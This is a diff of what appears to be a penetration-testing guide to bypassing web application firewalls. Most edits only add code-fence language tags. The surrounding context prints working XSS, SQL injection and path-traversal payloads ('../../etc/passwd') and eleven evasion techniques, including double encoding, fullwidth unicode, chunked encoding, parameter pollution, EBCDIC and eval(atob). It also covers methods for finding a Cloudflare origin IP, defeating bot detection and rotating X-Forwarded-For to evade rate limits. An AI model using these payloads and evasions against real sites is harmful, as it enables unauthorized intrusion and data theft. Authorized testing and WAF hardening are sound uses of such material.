@@ -41,7 +41,8 @@ Check response headers for WAF signatures:
 | `x-protected-by` | Various |
 
 **Regex for broad detection:**
-```
+
+```text
 cloudflare|akamai|incapsula|sucuri|ddos-guard|awselb|imperva|f5|barracuda
 ```
 
@@ -63,7 +64,8 @@ cloudflare|akamai|incapsula|sucuri|ddos-guard|awselb|imperva|f5|barracuda
 ### Confirm Block Behavior
 
 Send a known-bad payload to establish the baseline block response:
-```
+
+```sql
 GET /search?q=<script>alert(1)</script> HTTP/1.1
 GET /search?q=' OR 1=1-- HTTP/1.1
 GET /search?q=../../etc/passwd HTTP/1.1
@@ -80,7 +82,8 @@ Apply strategies in order. After each attempt, verify: (1) the request was not b
 ### Strategy 1 - Double Encoding
 
 WAFs decode URL-encoding once; the application decodes again:
-```
+
+```html
 # Original payload
 <script>alert(1)</script>
 
@@ -92,7 +95,8 @@ WAFs decode URL-encoding once; the application decodes again:
 ```
 
 For SQL injection:
-```
+
+```sql
 # Single encode
 ' OR 1=1--  ->  %27%20OR%201%3D1--
 
@@ -101,7 +105,8 @@ For SQL injection:
 ```
 
 For path traversal:
-```
+
+```text
 ..%252f..%252fetc%252fpasswd
 %252e%252e%252f%252e%252e%252fetc%252fpasswd
 ```
@@ -109,7 +114,8 @@ For path traversal:
 ### Strategy 2 - Case Mutation
 
 Browsers and SQL parsers are case-insensitive. WAF signature rules often are not:
-```
+
+```sql
 # XSS
 <ScRiPt>alert(1)</sCrIpT>
 <iMg SrC=x OnErRoR=alert(1)>
@@ -123,7 +129,8 @@ UnIoN SeLeCt NULL,NULL,NULL
 ### Strategy 3 - Unicode Fullwidth Characters
 
 ASCII characters mapped to fullwidth Unicode (U+FF00 range):
-```
+
+```html
 # Standard <  = U+003C
 # Fullwidth < = U+FF1C
 
@@ -135,7 +142,8 @@ Works when the application normalizes Unicode before processing but the WAF does
 ### Strategy 4 - Null Byte Injection
 
 Insert null bytes to terminate WAF string parsing while the application ignores them:
-```
+
+```html
 %00<script>alert(1)</script>
 file%00.jpg  (bypass extension checks)
 ```
@@ -143,7 +151,8 @@ file%00.jpg  (bypass extension checks)
 ### Strategy 5 - Comment Injection (SQL)
 
 Break SQL keywords with inline comments so the WAF regex does not match:
-```
+
+```text
 UN/**/ION SEL/**/ECT
 UN/**/ION+SEL/**/ECT+1,2,3--
 /*!50000UNION*/+/*!50000SELECT*/+1,2,3
@@ -154,7 +163,8 @@ MySQL version-conditional comments (`/*!50000 ... */`) execute on MySQL >= 5.0 b
 ### Strategy 6 - Chunked Transfer Encoding
 
 Split the payload across HTTP chunks so the WAF inspects each fragment in isolation:
-```
+
+```http
 Transfer-Encoding: chunked
 
 3
@@ -176,11 +186,13 @@ The application reassembles the full body. Many WAFs do not reassemble before in
 ### Strategy 7 - HTTP Parameter Pollution (HPP)
 
 Duplicate parameters - the WAF inspects the first value, the application uses the last (or concatenates):
-```
+
+```html
 ?q=safe&q=<script>alert(1)</script>
 ```
 
 Backend behavior varies:
+
 - **PHP** uses the last value
 - **ASP.NET** concatenates with comma
 - **Java (Spring)** uses the first by default
@@ -189,7 +201,8 @@ Backend behavior varies:
 ### Strategy 8 - Content-Type Switching
 
 WAF inspects one content type but the application accepts another:
-```
+
+```http
 # WAF expects form-urlencoded, switch to JSON
 Content-Type: application/json
 {"q": "<script>alert(1)</script>"}
@@ -206,7 +219,8 @@ Content-Disposition: form-data; name="q"
 ### Strategy 9 - EBCDIC Charset
 
 POST with charset=ibm500 header. The WAF expects ASCII/UTF-8, the application decodes EBCDIC:
-```
+
+```http
 Content-Type: application/x-www-form-urlencoded; charset=ibm500
 ```
 
@@ -215,6 +229,7 @@ The body is encoded in IBM EBCDIC code page 500. Limited to POST requests.
 ### Strategy 10 - JavaScript Encoding Tricks
 
 Avoid string literals that WAFs match:
+
 ```javascript
 // fromCharCode - no angle brackets or quotes
 String.fromCharCode(60,115,99,114,105,112,116,62,97,108,101,114,116,40,49,41)
@@ -232,6 +247,7 @@ eval(atob('YWxlcnQoMSk='))
 ### Strategy 11 - Nested/Recursive Tags
 
 Exploit single-pass sanitization that removes bad tags once:
+
 ```html
 <!-- Filter removes <script> once, leaving a valid tag -->
 <scrip<script>t>alert(1)</scrip</script>t>
@@ -249,6 +265,7 @@ Exploit single-pass sanitization that removes bad tags once:
 **Most common WAF encountered.** Cloudflare operates as reverse proxy - all traffic routes through their edge.
 
 **Origin IP Discovery (complete bypass):**
+
 1. **Historical DNS** - SecurityTrails, ViewDNS.info, DNS Dumpster for A/AAAA records predating Cloudflare migration
 2. **Subdomains** - `mail.target.com`, `ftp.target.com`, `staging.target.com` may point directly to origin
 3. **Email headers** - trigger an email from the target (contact form), inspect `Received:` headers for mail server IPs (often same infrastructure)
@@ -256,17 +273,20 @@ Exploit single-pass sanitization that removes bad tags once:
 5. **IPv6** - domain may have AAAA record pointing to origin while A record uses Cloudflare
 
 **Rule evasion:**
+
 - Cloudflare WAF is based on OWASP CRS with custom rules
 - Paranoia level varies by plan (Free/Pro/Business/Enterprise)
 - Double encoding and unicode fullwidth are most effective
 - Content-Type switching (JSON body) often bypasses form-focused rules
 
 **Bot Fight Mode bypass:**
+
 - TLS fingerprint (JA3/JA4) distinguishes automation from real browsers
 - Use TLS fingerprint impersonation (curl-impersonate, impersonator-okhttp)
 - Headless browser with stealth patches (playwright-extra, puppeteer-extra-plugin-stealth)
 
 **Rate limiting:**
+
 - Per IP/session - rotate IPs via proxy pool
 - Respect `Retry-After` header
 - Implement exponential backoff
@@ -322,7 +342,7 @@ When a working evasion strategy is found, apply it systematically to fuzzing:
 
 ### Key Wordlists
 
-```
+```text
 # Injection detection
 xss.txt, sqli-time-based.txt, command-injection.txt, ssti-payloads.txt
 
@@ -339,6 +359,7 @@ burp-parameter-names.txt, common-api-params.txt
 ### Response Analysis
 
 Filter fuzzing results for anomalies:
+
 - **Status code** different from baseline
 - **Response size** significantly different (not just timestamp variation)
 - **Response time** abnormal (potential time-based injection)
@@ -346,7 +367,7 @@ Filter fuzzing results for anomalies:
 
 ### Rate Limit Bypass During Fuzzing
 
-```
+```http
 # Header rotation
 X-Forwarded-For: {random_ip}
 X-Real-IP: {random_ip}
@@ -379,6 +400,7 @@ After finding a successful evasion:
 ## False Negative Indicators
 
 Signs that the WAF is NOT effectively blocking:
+
 - Raw payload (`<script>alert(1)</script>`) returns 200 with payload reflected - WAF may be in monitor-only mode
 - WAF blocks `<script>` but accepts `<img onerror>` or `<svg onload>` - incomplete rule coverage
 - GET blocked but POST accepted - rules applied only to query string
